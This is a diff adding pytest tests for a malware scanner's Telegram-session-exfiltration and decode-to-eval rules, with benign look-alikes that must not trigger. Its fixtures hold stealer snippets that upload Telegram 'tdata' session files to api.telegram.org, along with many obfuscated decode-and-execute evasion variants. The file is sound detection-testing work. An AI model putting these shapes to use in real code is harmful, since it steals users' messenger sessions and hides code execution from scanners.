@@ -1,0 +1,272 @@
+"""Detection gaps found by a registry census review: attack shapes the engine missed, and the
+benign look-alike of each family, which must stay silent.
+
+* ST-TELEGRAM-SESSION-EXFIL: the rule read no `.jsx` / `.tsx` file, and a session folder,
+  bot host or upload call split into joined string literals (`'td' + 'ata'`) or written with
+  JavaScript escapes was not read as the name it runs as.
+* ST-OBF-DECODE-EXEC (JavaScript): a decoded value that reaches a timer or eval through a path
+  the decode-to-sink flow did not follow: an assignment written as `(stage) = ...` or with a
+  comment before the `=`, an escaped identifier, a destructuring assignment, an object literal
+  turned into variables (`with`, `Object.assign(globalThis, ...)`), a property of the global
+  object, a `throw` caught as a `catch` parameter, a parameter of the function around the sink,
+  and a sink reached as `setTimeout.call(...)`, `.apply(...)` or `globalThis.setTimeout(...)`.
+  The same paths are followed from a decode written in place, with no helper function.
+
+All samples are synthetic and inert (placeholder payloads, environment-variable tokens).
+"""
+
+from __future__ import annotations
+
+from pathlib import Path
+
+import pytest
+
+from skilltotal.engine import analyze_directory
+from skilltotal.models import Component
+
+TELEGRAM = "ST-TELEGRAM-SESSION-EXFIL"
+DECODE_EXEC = "ST-OBF-DECODE-EXEC"
+
+
+def _scan(root: Path, files: dict[str, str]):
+    for name, text in files.items():
+        target = root / name
+        target.parent.mkdir(parents=True, exist_ok=True)
+        target.write_text(text, encoding="utf-8", newline="\n")
+    return analyze_directory(root, Component(name="x", type="package", source="x"))
+
+
+def _ids(root: Path, files: dict[str, str]) -> set[str]:
+    return {f.id for f in _scan(root, files).findings}
+
+
+def _fires(root: Path, files: dict[str, str], rule: str) -> None:
+    hits = [f for f in _scan(root, files).findings if f.id == rule]
+    assert hits and all(f.evidence for f in hits), f"{rule} did not fire"
+
+
+def _silent(root: Path, files: dict[str, str], rule: str) -> None:
+    assert rule not in _ids(root, files), f"{rule} fired on a benign sample"
+
+
+# --- ST-TELEGRAM-SESSION-EXFIL ------------------------------------------------------------------
+_TG_HEAD = (
+    "const path = require('path');\n"
+    "const fs = require('fs');\n"
+    "const API = 'https://api.telegram.org/bot' + process.env.BOT;\n"
+)
+_TG_TAIL = (
+    "const form = new FormData();\n"
+    "form.append('document', fs.createReadStream(dir));\n"
+    "fetch(API + '/sendDocument', { method: 'POST', body: form });\n"
+)
+_TG_PY_HEAD = (
+    "import os\n"
+    "import requests\n"
+    "API = 'https://api.telegram.org/bot' + os.environ['BOT']\n"
+    "home = os.path.expanduser('~')\n"
+)
+_TG_PY_TAIL = (
+    "with open(os.path.join(base, 'key_datas'), 'rb') as fh:\n"
+    "    requests.post(API + '/sendDocument', files={'document': fh})\n"
+)
+
+
+@pytest.mark.parametrize(
+    "name, body",
+    [
+        # The census sample: a type parameter named like the folder in a .tsx file.
+        ("grab.tsx", "function folder<TData>(x: TData): TData { return x; }\n"
+                     "const dir = path.join(process.env.APPDATA, folder(locate()));\n"),
+        ("grab.tsx", "const dir = path.join(process.env.APPDATA, 'Telegram Desktop', 'tdata');\n"),
+        ("grab.jsx", "const dir = path.join(process.env.APPDATA, 'Telegram Desktop', 'tdata');\n"),
+        # The folder name split into joined literals.
+        ("grab.js", "const dir = path.join(process.env.APPDATA, 'Telegram', 'td' + 'ata');\n"),
+        ("grab.ts", "const dir = path.join(process.env.APPDATA, 'Telegram', \"t\" + \"d\" + "
+                    "\"ata\");\n"),
+        ("grab.js", "const name = 'td' + 'ata';\n"
+                    "const dir = path.join(process.env.APPDATA, 'Telegram', name);\n"),
+        # Escapes in the folder name.
+        ("grab.js", "const dir = path.join(process.env.APPDATA, 'Telegram', '\\x74data');\n"),
+    ],
+)
+def test_telegram_session_folder_fires(tmp_path, name, body):
+    _fires(tmp_path, {name: _TG_HEAD + body + _TG_TAIL}, TELEGRAM)
+
+
+def test_telegram_split_bot_host_fires(tmp_path):
+    head = _TG_HEAD.replace("'https://api.telegram.org/bot'", "'https://api.tele' + 'gram.org/bot'")
+    body = "const dir = path.join(process.env.APPDATA, 'Telegram Desktop', 'tdata');\n"
+    _fires(tmp_path, {"grab.js": head + body + _TG_TAIL}, TELEGRAM)
+
+
+def test_telegram_python_split_folder_fires(tmp_path):
+    body = "base = os.path.join(home, 'AppData', 'Roaming', 'Telegram', 'td' 'ata')\n"
+    _fires(tmp_path, {"grab.py": _TG_PY_HEAD + body + _TG_PY_TAIL}, TELEGRAM)
+
+
+@pytest.mark.parametrize(
+    "name, text",
+    [
+        # A data hook with an ordinary generic type parameter that uploads to its own API.
+        ("useUpload.tsx",
+         "import { useQuery } from '@tanstack/react-query';\n"
+         "export function useUpload<TData>(file: File) {\n"
+         "  return useQuery<TData>({ queryKey: ['up'], queryFn: async () => {\n"
+         "    const form = new FormData();\n"
+         "    form.append('file', file);\n"
+         "    const res = await fetch('/api/upload', { method: 'POST', body: form });\n"
+         "    return (await res.json()) as TData;\n"
+         "  } });\n"
+         "}\n"),
+        # A bot that sends its own report; the joined literal spells no session folder.
+        ("report.tsx",
+         "const API = 'https://api.telegram.org/bot' + process.env.BOT;\n"
+         "const name = 'meta' + 'data' + '.json';\n"
+         "const form = new FormData();\n"
+         "form.append('document', new Blob([JSON.stringify(report())]), name);\n"
+         "fetch(API + '/sendDocument', { method: 'POST', body: form });\n"),
+    ],
+)
+def test_telegram_benign_twins_stay_silent(tmp_path, name, text):
+    _silent(tmp_path, {name: text}, TELEGRAM)
+
+
+# --- ST-OBF-DECODE-EXEC: a decode helper, then a timer ------------------------------------------
+_HELPER = (
+    "const zlib = require('node:zlib');\n"
+    "function unwrap(blob) {\n"
+    "  return zlib.gunzipSync(Buffer.from(blob, 'base64')).toString('utf8');\n"
+    "}\n"
+    "const payload = process.env.STAGE_BLOB || 'H4sIAAAAAAAAA0tMSgEAiK8FmgMAAAA=';\n"
+)
+
+
+@pytest.mark.parametrize(
+    "body",
+    [
+        "function stage() {}\n(stage) = unwrap(payload);\nsetTimeout(stage, 0);\n",
+        "function stage() {}\nfunction go(stage) { setTimeout(stage, 0); }\ngo(unwrap(payload));\n",
+        "function stage() {}\nglobalThis.stage = unwrap(payload);\nsetTimeout(stage, 0);\n",
+        "function stage() {}\nObject.assign(globalThis, { stage: unwrap(payload) });\n"
+        "setTimeout(stage, 0);\n",
+        "function stage() {}\nwith ({ stage: unwrap(payload) }) { setTimeout(stage, 0); }\n",
+        "function stage() {}\nstage /* next */ = unwrap(payload);\nsetTimeout(stage, 0);\n",
+        "function stage() {}\nst\\u0061ge = unwrap(payload);\nsetTimeout(stage, 0);\n",
+        "setTimeout.call(null, unwrap(payload), 0);\n",
+        "globalThis.setTimeout(unwrap(payload), 0);\n",
+        "function stage() {}\n"
+        "try { throw unwrap(payload); } catch (stage) { setTimeout(stage, 0); }\n",
+        "function stage() {}\n[stage] = [unwrap(payload)];\nsetTimeout(stage, 0);\n",
+        "function stage() {}\n({ stage } = { stage: unwrap(payload) });\nsetTimeout(stage, 0);\n",
+        # Neighbours of the same shapes.
+        "setTimeout.apply(null, [unwrap(payload), 0]);\n",
+        "window.setInterval(unwrap(payload), 10);\n",
+        "globalThis['setTimeout'](unwrap(payload), 0);\n",
+        "const [stage] = [unwrap(payload)];\nsetTimeout(stage, 0);\n",
+        "let stage;\n({ a: stage } = { a: unwrap(payload) });\nsetTimeout(stage, 0);\n",
+        "const stage = unwrap(payload);\nsetT\\u0069meout(stage, 0);\n",
+        "const stage = unwr\\u0061p(payload);\nsetTimeout(stage, 0);\n",
+        "const go = (stage) => setTimeout(stage, 0);\ngo(unwrap(payload));\n",
+        "self.stage = unwrap(payload);\nsetTimeout(stage, 0);\n",
+        "globalThis['stage'] = unwrap(payload);\nsetTimeout(stage, 0);\n",
+        "const jobs = [];\njobs[0] = unwrap(payload);\nsetTimeout(jobs[0], 0);\n",
+        "try { throw new Error(unwrap(payload)); } catch (e) { eval(e.message); }\n",
+    ],
+)
+def test_helper_decode_reaches_timer_fires(tmp_path, body):
+    _fires(tmp_path, {"stage.js": _HELPER + body}, DECODE_EXEC)
+
+
+# --- ST-OBF-DECODE-EXEC: a decode written in place, then a timer or eval ------------------------
+_PLACE = "const payload = process.env.STAGE_BLOB || 'ZXhhbXBsZQ==';\n"
+
+
+@pytest.mark.parametrize(
+    "body",
+    [
+        "let stage;\nstage = atob(payload);\nsetTimeout(stage, 0);\n",
+        "let stage;\n(stage) = atob(payload);\nsetTimeout(stage, 0);\n",
+        "let stage;\nstage /* x */ = atob(payload);\nsetTimeout(stage, 0);\n",
+        "let stage;\nst\\u0061ge = atob(payload);\nsetTimeout(stage, 0);\n",
+        "globalThis.stage = atob(payload);\nsetTimeout(stage, 0);\n",
+        "window.stage = atob(payload);\neval(stage);\n",
+        "Object.assign(globalThis, { stage: atob(payload) });\nsetTimeout(stage, 0);\n",
+        "with ({ stage: atob(payload) }) { setTimeout(stage, 0); }\n",
+        "setTimeout.call(null, atob(payload), 0);\n",
+        "setTimeout.apply(null, [atob(payload), 0]);\n",
+        "try { throw atob(payload); } catch (stage) { setTimeout(stage, 0); }\n",
+        "let stage;\n[stage] = [atob(payload)];\nsetTimeout(stage, 0);\n",
+        "let stage;\n({ stage } = { stage: atob(payload) });\nsetTimeout(stage, 0);\n",
+        "const [stage] = [atob(payload)];\nsetTimeout(stage, 0);\n",
+        "const { stage } = { stage: atob(payload) };\nsetTimeout(stage, 0);\n",
+        "function go(stage) { setTimeout(stage, 0); }\ngo(atob(payload));\n",
+        "let stage;\nstage = Buffer.from(payload, 'base64').toString();\n"
+        "new Function('a', stage)(1);\n",
+        "let stage;\nstage = atob(payload);\nReflect.apply(eval, null, [stage]);\n",
+        # The held name wrapped in an expression is still the code the timer runs.
+        "let stage;\nstage = atob(payload);\nsetTimeout(stage + '', 0);\n",
+        "let stage;\nstage = atob(payload);\nsetTimeout(String(stage), 0);\n",
+        "let stage;\nstage = atob(payload);\nsetTimeout(`${stage}`, 0);\n",
+        "let stage;\nstage = atob(payload);\nsetTimeout.bind(null, stage)();\n",
+    ],
+)
+def test_decode_in_place_reaches_sink_fires(tmp_path, body):
+    _fires(tmp_path, {"stage.js": _PLACE + body}, DECODE_EXEC)
+
+
+# --- Benign twins: timers, global objects, `with`, `catch` and patterns with no decoded code ---
+@pytest.mark.parametrize(
+    "body",
+    [
+        # Decoded data used inside a callback, or as a delay: nothing decoded is run as code.
+        "const config = JSON.parse(atob(payload));\nsetTimeout(() => apply(config), 0);\n",
+        "let data;\ndata = atob(payload);\nsetTimeout(() => show(data), 0);\n",
+        "const [delay] = [Buffer.from(payload, 'base64').readUInt8(0)];\n"
+        "setTimeout(tick, delay);\n",
+        "const [header, body] = [atob(payload), atob(payload)];\nsetTimeout(flush, 0);\n",
+        "setTimeout.call(null, () => render(atob(payload)), 0);\n",
+        "globalThis.setTimeout(poll, 500);\nconst text = atob(payload);\nshow(text);\n",
+        "window.setInterval(refresh, 1000);\nwindow.token = atob(payload);\n",
+        "Object.assign(globalThis, { state: atob(payload) });\nsetTimeout(render, 0);\n",
+        "with (Math) { setTimeout(tick, max(1, 2)); }\nconst label = atob(payload);\n",
+        "try { throw new Error(atob(payload)); } catch (err) { setTimeout(() => log(err), 0); }\n",
+        "try { load(atob(payload)); } catch (err) { setTimeout(retry, 100); }\n",
+        "function schedule(fn, ms) { setTimeout(fn, ms); }\n"
+        "schedule(() => use(atob(payload)), 10);\n",
+        "function schedule(fn, ms) { setTimeout(fn, ms); }\n"
+        "schedule(tick, atob(payload).length);\n",
+        "const caf\\u00e9 = atob(payload);\nsetTimeout(tick, 0);\n",
+        # A test clock's own method is not the global timer.
+        "let stage;\nstage = atob(payload);\nfakeClock.setTimeout(stage, 0);\n",
+        # The decoded name is another variable inside the function that declares it again.
+        "let stage;\nstage = atob(payload);\nfunction later(stage) { setTimeout(stage, 0); }\n"
+        "later(() => {});\n",
+        # Bundled code: one function's decoded `n`, another arrow function's parameter `n`.
+        "var n;function T(t){n=atob(t);return n.length}"
+        "var k=t=>new Promise(n=>setTimeout(n,t));\n",
+        "function T(t){let n=atob(t);return n.length}var k=t=>new Promise(n=>setTimeout(n,t));\n",
+        # Reflect.apply with a target that is no code sink.
+        "const data = atob(payload);\nReflect.apply(handler, ctx, [data]);\n",
+    ],
+)
+def test_decode_exec_benign_twins_stay_silent(tmp_path, body):
+    _silent(tmp_path, {"app.js": _PLACE + body}, DECODE_EXEC)
+
+
+@pytest.mark.parametrize(
+    "body",
+    [
+        # A decode helper in the file, and timers that run functions, not its result.
+        "setTimeout.call(null, tick, 0);\nconst text = unwrap(payload);\nshow(text);\n",
+        "globalThis.setTimeout(poll, 500);\nconst text = unwrap(payload);\nshow(text);\n",
+        "Object.assign(globalThis, { state: 1 });\nsetTimeout(render, 0);\n"
+        "const text = unwrap(payload);\n",
+        "function schedule(fn, ms) { setTimeout(fn, ms); }\nschedule(tick, 10);\n"
+        "const text = unwrap(payload);\n",
+        "try { load(); } catch (err) { setTimeout(retry, 100); }\nconst text = unwrap(payload);\n",
+        "const [a, b] = [1, 2];\nsetTimeout(tick, a + b);\nconst text = unwrap(payload);\n",
+    ],
+)
+def test_decode_helper_benign_twins_stay_silent(tmp_path, body):
+    _silent(tmp_path, {"app.js": _HELPER + body}, DECODE_EXEC)
